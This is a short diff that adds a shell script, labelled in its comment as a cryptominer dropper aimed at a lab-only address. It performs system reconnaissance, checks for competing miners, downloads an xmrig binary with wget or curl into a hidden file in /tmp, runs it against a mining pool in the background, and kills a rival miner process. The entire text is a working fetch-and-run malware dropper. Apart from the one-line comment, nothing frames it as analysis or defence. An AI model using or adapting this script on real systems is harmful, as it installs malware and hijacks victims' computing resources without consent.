@@ -1,0 +1,8 @@
+# Miner dropper: recon, check for competing miners, download (to a lab-only address that does not exist), run
+uname -a; nproc
+ps aux | grep -i [m]iner
+cd /tmp || cd /var/tmp
+wget -q -T 3 http://192.168.56.20:8000/xmrig -O .x || curl -s -m 3 http://192.168.56.20:8000/xmrig -o .x
+chmod +x .x
+./.x -o 192.168.56.20:3333 --donate-level 1 -B || true
+pkill -f kdevtmpfsi || true
